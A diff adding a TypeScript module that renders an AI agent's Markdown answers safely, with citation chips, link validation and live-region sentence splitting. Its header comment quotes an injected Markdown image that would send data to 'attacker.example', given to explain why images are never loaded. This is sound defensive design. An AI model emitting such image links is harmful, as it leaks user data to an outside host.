@@ -1,0 +1,184 @@
+/**
+ * An Ask the agent answer as the page draws it (SAG-09 step 8), without React.
+ *
+ * - The text is Markdown, read by SPC-05's comment reader (`parseCommentInline`) plus headings, and drawn as elements,
+ *   never as HTML: raw HTML shows as the text it is; an image is never loaded, only its alt text shows (so an injected
+ *   `![x](https://attacker.example/?q=<data>)` sends nothing out); a link shows its full address and opens only on a
+ *   click, in a new tab with `rel="noopener noreferrer"`, and only for `http`, `https` and `mailto` (SPC-15's
+ *   `isSafeHref`).
+ * - Citations: the server keeps in the text only the markers it made a citation of (`citations[].marker`); each
+ *   becomes a chip. While an answer streams its markers are not resolved yet, so they are hidden, as is the fenced
+ *   `json` block of its proposals (the server takes it out when the answer ends).
+ * - A doc chip leads to the document at the cited heading (`#<slug>`), a kb chip to the project's knowledge files, a
+ *   code chip to the file at the commit the turn read: only an `https` (or `http`) address the server made, never
+ *   one with `..`.
+ * - The live region reads whole sentences, not every piece of text (`sentencesOf`).
+ */
+import { isSafeHref } from '@nexgile/spec-editor'
+import type { AgentChatCitation } from '@nexgile/platform-client'
+import type { SpecDocKind } from '@nexgile/spec-model/types'
+import { parseCommentInline, type CommentInline } from '../../comments/markdown'
+import { knowledgePath, projectDocPath, specPath, SPEC_DOCUMENT_KINDS } from '../../paths'
+
+export type AnswerInline = CommentInline | { type: 'citation'; index: number }
+
+export type AnswerBlock =
+  | { type: 'heading'; level: number; content: AnswerInline[] }
+  | { type: 'paragraph'; content: AnswerInline[] }
+  | { type: 'list'; ordered: boolean; items: AnswerInline[][] }
+  | { type: 'code'; text: string }
+
+/** A marker as the prompt asks for it (`[doc:…]`, `[kb:…]`, `[code:…]`), with the space before it. */
+const MARKER = /[ \t]*\[(?:doc|kb|code):[^\]\n]{1,600}\]/g
+/** The start of a marker at the very end of streaming text (the rest has not arrived yet). */
+const PARTIAL_MARKER = /\[(?:d(?:o(?:c)?)?|k(?:b)?|c(?:o(?:d(?:e)?)?)?)?(?::[^\]\n]{0,600})?$/
+/** Placeholders for citations inside the text while it is read (never typed by anyone: a NUL). */
+const SLOT = /\u0000(\d{1,3})\u0000/g
+
+/**
+ * What of an answer's text shows: a streaming answer without its markers, a marker still arriving, and its proposals
+ * block (from a ```json fence on); a finished answer as the server stored it.
+ */
+export function visibleAnswerText(text: string, streaming: boolean): string {
+  if (!streaming) return text
+  let out = text
+  const fence = out.search(/(^|\n)\s{0,3}```json\b/)
+  if (fence !== -1) out = out.slice(0, fence)
+  // a marker goes with the space before it, so "asked [doc:…]." reads "asked."
+  return out.replace(MARKER, '').replace(PARTIAL_MARKER, '').replace(/[ \t]+\n/g, '\n')
+}
+
+const HEADING = /^\s{0,3}(#{1,6})\s+(.*?)\s*#*\s*$/
+const BULLET = /^\s{0,3}[-*+]\s+(.*)$/
+const NUMBERED = /^\s{0,3}\d{1,9}[.)]\s+(.*)$/
+
+function inline(text: string): AnswerInline[] {
+  const out: AnswerInline[] = []
+  for (const part of parseCommentInline(text)) {
+    // a citation's placeholder stays whole in a text part (the reader never splits a NUL); one inside bold, italic,
+    // code or a link's words comes right after that part
+    if (part.type !== 'text') {
+      const words = part.type === 'strong' || part.type === 'em' || part.type === 'code' || part.type === 'link' ? part.text : ''
+      const inside = [...words.matchAll(SLOT)].map((m) => Number(m[1]))
+      out.push(inside.length > 0 ? ({ ...part, text: words.replace(SLOT, '') } as CommentInline) : part)
+      for (const index of inside) out.push({ type: 'citation', index })
+      continue
+    }
+    let at = 0
+    for (const m of part.text.matchAll(SLOT)) {
+      if (m.index! > at) out.push({ type: 'text', text: part.text.slice(at, m.index) })
+      out.push({ type: 'citation', index: Number(m[1]) })
+      at = m.index! + m[0].length
+    }
+    if (at < part.text.length) out.push({ type: 'text', text: part.text.slice(at) })
+  }
+  return out
+}
+
+/** An answer's text as blocks, its citations' markers as `citation` parts (by their index in `citations`). */
+export function answerBlocks(text: string, citations: readonly Pick<AgentChatCitation, 'marker'>[] = []): AnswerBlock[] {
+  // a NUL typed by anyone is dropped, so only the placeholders below are read as citations
+  let body = text.replace(/\r\n?/g, '\n').replace(/\u0000/g, '')
+  citations.forEach((c, i) => {
+    if (c.marker) body = body.split(c.marker).join(`\u0000${i}\u0000`)
+  })
+  const lines = body.split('\n')
+  const blocks: AnswerBlock[] = []
+  let paragraph: string[] = []
+  const flush = () => {
+    if (paragraph.length > 0) blocks.push({ type: 'paragraph', content: inline(paragraph.join('\n')) })
+    paragraph = []
+  }
+  for (let i = 0; i < lines.length; i++) {
+    const line = lines[i]!
+    if (/^\s{0,3}```/.test(line)) {
+      flush()
+      const code: string[] = []
+      i++
+      while (i < lines.length && !/^\s{0,3}```\s*$/.test(lines[i]!)) code.push(lines[i++]!)
+      blocks.push({ type: 'code', text: code.join('\n').replace(SLOT, '') })
+      continue
+    }
+    const heading = HEADING.exec(line)
+    if (heading) {
+      flush()
+      blocks.push({ type: 'heading', level: heading[1]!.length, content: inline(heading[2]!) })
+      continue
+    }
+    const bullet = BULLET.exec(line)
+    const numbered = bullet ? null : NUMBERED.exec(line)
+    if (bullet || numbered) {
+      flush()
+      const ordered = numbered !== null
+      const items: AnswerInline[][] = []
+      let j = i
+      while (j < lines.length) {
+        const m = (ordered ? NUMBERED : BULLET).exec(lines[j]!)
+        if (!m) break
+        items.push(inline(m[1]!))
+        j++
+      }
+      blocks.push({ type: 'list', ordered, items })
+      i = j - 1
+      continue
+    }
+    if (line.trim() === '') flush()
+    else paragraph.push(line)
+  }
+  flush()
+  return blocks
+}
+
+/** Where a page of the project is (the address of the page the chat is on). */
+export interface ChatPlace {
+  orgSlug: string
+  projectKey: string
+}
+
+/** Where a citation leads, or null (its chip then is text only). */
+export function citationHref(c: AgentChatCitation, place: ChatPlace | null): string | null {
+  if (c.kind === 'code') {
+    // the server made it from a repository connected to the project; checked again here
+    if (!/^https?:\/\//i.test(c.url) || !isSafeHref(c.url) || c.url.includes('/../') || c.path.split('/').includes('..')) return null
+    return c.url
+  }
+  if (!place) return null
+  if (c.kind === 'kb') return knowledgePath(place.orgSlug, place.projectKey)
+  const hash = c.blockId ? `#${encodeURIComponent(c.blockId)}` : ''
+  if (c.specSlug && (SPEC_DOCUMENT_KINDS as readonly string[]).includes(c.documentKind)) return `${specPath(place.orgSlug, place.projectKey, c.specSlug, c.documentKind as SpecDocKind)}${hash}`
+  if (c.documentName) return `${projectDocPath(place.orgSlug, place.projectKey, c.documentName)}${hash}`
+  return null
+}
+
+/** A chip's words: the document and its heading, the knowledge file and its section, or the file and its line. */
+export function citationLabel(c: AgentChatCitation): string {
+  if (c.kind === 'code') return `${c.repository}/${c.path}${c.line ? `:${c.line}` : ''}`
+  if (c.kind === 'kb') return c.section ? `${c.title} › ${c.section}` : c.title
+  const doc = c.specName ? `${c.specName} › ${c.title}` : c.title
+  return c.blockId ? `${doc} › ${c.blockId}` : doc
+}
+
+/**
+ * The whole sentences of an answer's text, as plain words, for the live region: while it streams, the last one
+ * counts only once a sentence end follows it; once it ended, all of it.
+ */
+export function sentencesOf(text: string, done: boolean): string[] {
+  const plain = text
+    .replace(/```[\s\S]*?(```|$)/g, ' ')
+    .replace(/!\[([^\]\n]*)\]\([^)\n]*\)/g, '$1')
+    .replace(/\[([^\]\n]+)\]\([^)\n]*\)/g, '$1')
+    .replace(/[#*`>_]+/g, ' ')
+    .replace(/\s+/g, ' ')
+    .trim()
+  const out: string[] = []
+  const re = /(?:[^.!?]|[.!?](?!\s|$))+[.!?]+(?=\s|$)/g
+  let end = 0
+  for (const m of plain.matchAll(re)) {
+    // while streaming, a sentence at the very end may still go on ("1." of "1.5")
+    if (!done && m.index! + m[0].length === plain.length) break
+    out.push(m[0].trim())
+    end = m.index! + m[0].length
+  }
+  if (done && end < plain.length && plain.slice(end).trim()) out.push(plain.slice(end).trim())
+  return out
+}
